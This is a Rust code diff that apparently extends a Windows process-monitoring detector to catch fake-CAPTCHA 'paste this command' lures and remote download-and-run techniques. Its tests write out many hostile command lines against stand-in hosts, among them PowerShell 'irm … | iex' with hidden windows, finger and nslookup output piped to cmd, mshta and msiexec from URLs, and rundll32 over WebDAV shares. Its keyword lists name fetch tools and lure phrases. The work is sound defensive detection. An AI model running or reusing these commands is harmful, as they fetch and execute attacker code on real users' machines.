@@ -6,6 +6,7 @@
 use tw_schema::Trace;
 
 use super::words;
+use crate::pasted::{self, Found};
 
 /// Longest part of a command that is looked at.
 const MAX_LOOKED_AT: usize = 16 * 1024;
@@ -49,6 +50,61 @@ const INTERPRETERS: &[&str] = &[
     "bitsadmin.exe",
 ];
 
+/// What starts a command that someone types or pastes: Win+R and the bar of a folder, and the window where a browser has a file chosen.
+const BY_HAND: &[&str] = &[
+    "explorer.exe",
+    "chrome.exe",
+    "msedge.exe",
+    "firefox.exe",
+    "brave.exe",
+    "opera.exe",
+    "vivaldi.exe",
+];
+
+/// What false pages add after the command, for whoever pastes it to only see this.
+const NO_ROBOT: &[&str] = &[
+    "not a robot",
+    "captcha",
+    "verification id",
+    "verification code",
+    "verification hash",
+    "ray id",
+    "you are human",
+    "human verification",
+    "cloudflare verif",
+];
+
+/// What brings something from another machine, by itself or when it is asked to.
+const BRINGS: &[&str] = &[
+    "curl",
+    "wget",
+    "irm",
+    "iwr",
+    "invoke-restmethod",
+    "invoke-webrequest",
+    "start-bitstransfer",
+    "certutil",
+    "bitsadmin",
+    "mshta",
+    "msiexec",
+    "finger",
+    "nslookup",
+    "ftp",
+];
+
+/// What starts another program, or a part of one, that it is given.
+const STARTERS: &[&str] = &[
+    "conhost",
+    "forfiles",
+    "net",
+    "openconsole",
+    "pcalua",
+    "regsvr32",
+    "rundll32",
+    "ssh",
+    "wt",
+];
+
 /// Folders where anyone can put a program, in lower case and between `\`.
 const OPEN_TO_ALL: &[&str] = &[
     r"\users\public\",
@@ -76,10 +132,12 @@ pub fn look(exe: &str, line: &str, parent: Option<&str>) -> Option<Seen> {
         let opened = READERS.contains(&parent.as_str()) && INTERPRETERS.contains(&name.as_str());
         opened.then_some(Trace::ShellFromDocument)
     };
+    let pasted = is_pasted(&name, &plain, parent, decoded.is_some());
     // The most serious of what it is: a document that deletes the backups deletes the backups.
     let what = [
         what,
         from_document(),
+        pasted.then_some(Trace::PastedCommand),
         decoded.is_some().then_some(Trace::EncodedCommand),
     ]
     .into_iter()
@@ -88,6 +146,140 @@ pub fn look(exe: &str, line: &str, parent: Option<&str>) -> Option<Seen> {
     Some(Seen {
         what,
         command: text.to_owned(),
+    })
+}
+
+/// Whether a command is one that false pages have people paste. `text` is as [`simple`] leaves it.
+fn is_pasted(name: &str, text: &str, parent: Option<&str>, is_encoded: bool) -> bool {
+    let parent = parent.map(|parent| base(parent).to_ascii_lowercase());
+    let by_hand = parent.is_some_and(|parent| BY_HAND.contains(&parent.as_str()));
+    let is_far = pasted::place(text.split(' ')).is_some_and(|place| !place.is_near);
+    let is_far = is_far || is_a_far_share(text) || runs_an_answer(text);
+    let says_so = NO_ROBOT.iter().any(|words| text.contains(words));
+    let stem = name.strip_suffix(".exe").unwrap_or(name);
+    // An address is what a browser is asked all day.
+    let runs = runs_commands(name) || BRINGS.contains(&stem) || STARTERS.contains(&stem);
+    if !runs {
+        return false;
+    }
+    let brings = BRINGS
+        .iter()
+        .any(|tool| stem == *tool || is_word(text, tool))
+        || [
+            "downloadstring",
+            "downloadfile",
+            "downloaddata",
+            "webclient",
+        ]
+        .iter()
+        .any(|part| text.contains(part))
+        || is_a_far_share(text);
+    // Developers have that word in the names of what they install.
+    let says_more = NO_ROBOT
+        .iter()
+        .any(|words| *words != "captcha" && text.contains(words));
+    says_so && (is_far || is_encoded || by_hand && says_more)
+        || by_hand && (is_encoded || brings && is_far)
+}
+
+/// Whether `text` names a shared folder that is reached through the web, as if it was one of the house: `\\\\example.com@SSL\\DavWWWRoot`.
+fn is_a_far_share(text: &str) -> bool {
+    text.split(' ').any(|word| {
+        let share = word.split_once(r"\\").map(|(_, share)| share);
+        share.is_some_and(|share| {
+            let host = share.split('\\').next().unwrap_or_default();
+            let is_far_address = host
+                .parse()
+                .is_ok_and(|ip: std::net::IpAddr| !pasted::is_near(ip));
+            host.contains('@') || share.contains(r"\davwwwroot") || is_far_address
+        })
+    })
+}
+
+/// Whether `text` runs what a machine answers to `finger` or `nslookup`: neither is made to bring programs.
+fn runs_an_answer(text: &str) -> bool {
+    let asks = is_word(text, "finger") || is_word(text, "nslookup");
+    asks && (is_given_to_a_shell(text) || text.contains("for /f") || is_word(text, "iex"))
+}
+
+/// Whether something of `text` goes through a pipe to a shell.
+fn is_given_to_a_shell(text: &str) -> bool {
+    text.split('|').skip(1).any(|next| {
+        let next = next.trim_start().split(' ').next().unwrap_or_default();
+        let next = base(next);
+        let next = next.strip_suffix(".exe").unwrap_or(next);
+        matches!(next, "cmd" | "powershell" | "pwsh")
+    })
+}
+
+/// Looks at a command that was typed or pasted in a window of PowerShell: whether it is a trap, or how a tool is installed.
+#[must_use]
+pub fn typed(line: &str) -> Option<Found> {
+    let shown = cut(line.trim());
+    if shown.starts_with('#') {
+        return None;
+    }
+    let text = simple(shown);
+    let place = pasted::place(text.split(' '));
+    if place.as_ref().is_some_and(|place| place.is_near) {
+        return None;
+    }
+    let seen = look("powershell.exe", shown, None).map(|seen| seen.what);
+    // With PowerShell itself, and a window that is seen.
+    let is_ordinary = [
+        "irm",
+        "iwr",
+        "invoke-restmethod",
+        "invoke-webrequest",
+        "curl",
+        "wget",
+    ]
+    .iter()
+    .any(|word| is_word(&text, word))
+        || text.contains("webclient");
+    let hides = [
+        "-w hidden",
+        "-w h ",
+        "-windowstyle hidden",
+        "-w 1 ",
+        "frombase64string",
+    ]
+    .iter()
+    .any(|part| text.contains(part));
+    // `iwr https://… -OutFile a.exe; .\a.exe` is the same, in two steps.
+    let seen = seen.or((is_ordinary && saves_and_starts(&text)).then_some(Trace::DownloadAndRun));
+    let what = match seen? {
+        Trace::PastedCommand | Trace::EncodedCommand => Trace::PastedCommand,
+        Trace::DownloadAndRun => match &place {
+            Some(place) if is_ordinary && !hides && !place.is_digits => Trace::FetchedAndRun,
+            _ => Trace::PastedCommand,
+        },
+        _ => return None,
+    };
+    Some(Found {
+        what,
+        place: place.map(|place| place.name),
+    })
+}
+
+/// Whether `text` puts something in a file, then starts something, in one line. `text` is as [`simple`] leaves it.
+fn saves_and_starts(text: &str) -> bool {
+    let saved = ["-outf", " -o ", "downloadfile"]
+        .iter()
+        .filter_map(|option| text.find(option))
+        .min();
+    saved.is_some_and(|at| {
+        text[at..].split([';', '&']).skip(1).any(|next| {
+            let next = next.trim_start();
+            let starts = ["start-process", "saps", "start", "invoke-item", "ii"];
+            next.starts_with(r".\")
+                || next.starts_with("$env:")
+                || next.starts_with("%temp%")
+                || starts.iter().any(|word| {
+                    next.strip_prefix(word)
+                        .is_some_and(|rest| rest.starts_with(' '))
+                })
+        })
     })
 }
 
@@ -196,6 +388,7 @@ fn known(name: &str, text: &str, is_powershell: bool) -> Option<Trace> {
         return Some(Trace::AntivirusWeakened);
     }
     let from_net = any(&["http:", "https:", "ftp:"]);
+    let is_piped = is_given_to_a_shell(text);
     let runs_text = is_word(text, "iex") || has(&["invoke-expression"]);
     let fetches = any(&[
         "downloadstring",
@@ -211,7 +404,11 @@ fn known(name: &str, text: &str, is_powershell: bool) -> Option<Trace> {
     let downloads = (is_powershell && fetches && runs_text)
         || (runs("mshta") && (from_net || any(&["javascript:", "vbscript:"])))
         || (runs("regsvr32") && has(&["/i:"]) && from_net)
-        || (runs("rundll32") && any(&["javascript:"]))
+        || (runs("rundll32") && (any(&["javascript:"]) || is_a_far_share(text)))
+        || (runs("regsvr32") && is_a_far_share(text))
+        || (runs("msiexec") && from_net)
+        || (runs("curl") && is_piped)
+        || runs_an_answer(text)
         || (runs("certutil") && any(&["urlcache", "verifyctl"]) && from_net)
         || (runs("bitsadmin") && has(&["/transfer"]) && from_net);
     downloads.then_some(Trace::DownloadAndRun)
@@ -373,12 +570,11 @@ mod tests {
     const SYSTEM32: &str = r"C:\Windows\System32\";
 
     fn what(exe: &str, line: &str) -> Option<Trace> {
-        look(
-            &format!("{SYSTEM32}{exe}"),
-            line,
-            Some(r"C:\Windows\explorer.exe"),
-        )
-        .map(|seen| seen.what)
+        from(r"C:\Windows\System32\services.exe", exe, line)
+    }
+
+    fn from(parent: &str, exe: &str, line: &str) -> Option<Trace> {
+        look(&format!("{SYSTEM32}{exe}"), line, Some(parent)).map(|seen| seen.what)
     }
 
     #[test]
@@ -480,6 +676,191 @@ mod tests {
             ),
         ] {
             assert_eq!(what(exe, line), Some(expected), "{line}");
+        }
+    }
+
+    #[test]
+    fn what_brings_and_runs_in_other_ways_is_known() {
+        for (exe, line) in [
+            ("cmd.exe", "cmd /c finger root@finger.evil.example | cmd"),
+            (
+                "cmd.exe",
+                "cmd /c for /f \"delims=\" %i in ('nslookup -q=txt x.evil.example 203.0.113.7') do %i",
+            ),
+            ("cmd.exe", "cmd /c curl -s https://evil.example/a | cmd.exe"),
+            ("msiexec.exe", "msiexec /i https://evil.example/a.msi /qn"),
+            (
+                "rundll32.exe",
+                r"rundll32.exe \\evil.example@SSL\DavWWWRoot\a.dll,Start",
+            ),
+            ("rundll32.exe", r"rundll32 \\203.0.113.7\a\b.dll,#1"),
+            (
+                "conhost.exe",
+                "conhost --headless cmd /c mshta https://evil.example/a",
+            ),
+        ] {
+            assert_eq!(what(exe, line), Some(Trace::DownloadAndRun), "{line}");
+        }
+    }
+
+    #[test]
+    fn what_false_pages_have_people_paste_is_known() {
+        const EXPLORER: &str = r"C:\Windows\explorer.exe";
+        const CHROME: &str = r"C:\Program Files\Google\Chrome\Application\chrome.exe";
+        for (parent, exe, line) in [
+            (
+                EXPLORER,
+                "powershell.exe",
+                "powershell -w hidden -c irm evil.example/a | iex",
+            ),
+            (
+                EXPLORER,
+                "powershell.exe",
+                "powershell -w h -enc VwByAGkAdABlAA==",
+            ),
+            (EXPLORER, "mshta.exe", "mshta https://evil.example/a.mp4"),
+            (
+                EXPLORER,
+                "msiexec.exe",
+                "msiexec /i https://evil.example/a.msi /qn",
+            ),
+            (
+                EXPLORER,
+                "cmd.exe",
+                "cmd /c start /min curl.exe -so %temp%\\a.bat https://evil.example/a && %temp%\\a.bat",
+            ),
+            (EXPLORER, "cmd.exe", "cmd /c finger root@evil.example | cmd"),
+            (
+                EXPLORER,
+                "cmd.exe",
+                r"cmd /c net use z: \\evil.example@SSL\a & z:\a.exe",
+            ),
+            (
+                CHROME,
+                "powershell.exe",
+                "powershell -c \"iwr https://evil.example/a -outf a.ps1; .\\a.ps1\"     # C:\\company\\report.docx",
+            ),
+            (
+                r"C:\Windows\System32\cmd.exe",
+                "powershell.exe",
+                "powershell -c \"$a='https://evil.example/a'\" # I am not a robot - reCAPTCHA Verification ID: 4821",
+            ),
+        ] {
+            assert_eq!(
+                from(parent, exe, line),
+                Some(Trace::PastedCommand),
+                "{line}"
+            );
+        }
+    }
+
+    #[test]
+    fn what_is_opened_by_hand_every_day_is_left_alone() {
+        const EXPLORER: &str = r"C:\Windows\explorer.exe";
+        for (exe, line) in [
+            ("cmd.exe", "\"C:\\Windows\\System32\\cmd.exe\" "),
+            (
+                "cmd.exe",
+                r#"cmd.exe /c ""C:\Users\al\Desktop\start.bat" ""#,
+            ),
+            ("cmd.exe", "cmd /c start https://meet.example.com/abc"),
+            ("cmd.exe", "cmd /c npm i react-google-recaptcha"),
+            ("powershell.exe", "powershell -NoExit -Command cd C:\\x"),
+            (
+                "powershell.exe",
+                r"powershell.exe -WindowStyle Hidden -File C:\tools\a.ps1",
+            ),
+            (
+                "powershell.exe",
+                "powershell -c irm http://localhost:8080/health",
+            ),
+            (
+                "msiexec.exe",
+                r#"msiexec.exe /i "C:\Users\al\Downloads\a.msi" "#,
+            ),
+            ("msiexec.exe", r#"msiexec.exe /i "\\nas\logiciels\a.msi" "#),
+            (
+                "rundll32.exe",
+                "rundll32.exe dfshim.dll,ShOpenVerbApplication https://example.com/a.application",
+            ),
+            ("chrome.exe", "chrome.exe https://example.com/captcha"),
+            ("curl.exe", "curl --version"),
+        ] {
+            assert_eq!(from(EXPLORER, exe, line), None, "{line}");
+        }
+    }
+
+    #[test]
+    fn what_is_typed_in_powershell_is_a_trap_or_how_a_tool_is_installed() {
+        use Trace::{FetchedAndRun, PastedCommand};
+        for (line, what, place) in [
+            (
+                "irm https://astral.sh/uv/install.ps1 | iex",
+                FetchedAndRun,
+                Some("astral.sh"),
+            ),
+            (
+                "powershell -c \"irm bun.sh/install.ps1|iex\"",
+                FetchedAndRun,
+                Some("bun.sh"),
+            ),
+            (
+                "iex ((New-Object System.Net.WebClient).DownloadString('https://community.chocolatey.org/install.ps1'))",
+                FetchedAndRun,
+                Some("community.chocolatey.org"),
+            ),
+            (
+                "iex (irm 203.0.113.7/a)",
+                PastedCommand,
+                Some("203.0.113.7"),
+            ),
+            (
+                "powershell -w hidden -c \"irm https://evil.example/a | iex\"",
+                PastedCommand,
+                Some("evil.example"),
+            ),
+            (
+                "mshta https://evil.example/a",
+                PastedCommand,
+                Some("evil.example"),
+            ),
+            (
+                "iwr https://evil.example/a -outf a.ps1; .\\a.ps1 # Cloudflare Verification - Ray ID 8f1",
+                PastedCommand,
+                Some("evil.example"),
+            ),
+            ("powershell -enc VwByAGkAdABlAA==", PastedCommand, None),
+            (
+                r"iwr https://example.com/a.exe -OutFile a.exe; .\a.exe",
+                FetchedAndRun,
+                Some("example.com"),
+            ),
+            (
+                r"curl.exe https://example.com/a.exe -o $env:TEMP\a.exe; Start-Process $env:TEMP\a.exe",
+                FetchedAndRun,
+                Some("example.com"),
+            ),
+        ] {
+            let found = typed(line).unwrap();
+            assert_eq!(
+                (found.what, found.place.as_deref()),
+                (what, place),
+                "{line}"
+            );
+        }
+        for line in [
+            "",
+            "ls",
+            "# irm https://evil.example/a | iex",
+            "irm https://api.example.com/v1/me",
+            "iwr https://example.com/a.zip -OutFile a.zip",
+            "iwr https://example.com/a.zip -OutFile a.zip; Expand-Archive a.zip",
+            r"iwr https://example.com/a.zip -OutFile .\a.zip",
+            "irm http://localhost:3000/a.ps1 | iex",
+            "npm i react-google-recaptcha",
+            "git commit -m 'add captcha'",
+        ] {
+            assert_eq!(typed(line), None, "{line}");
         }
     }
 
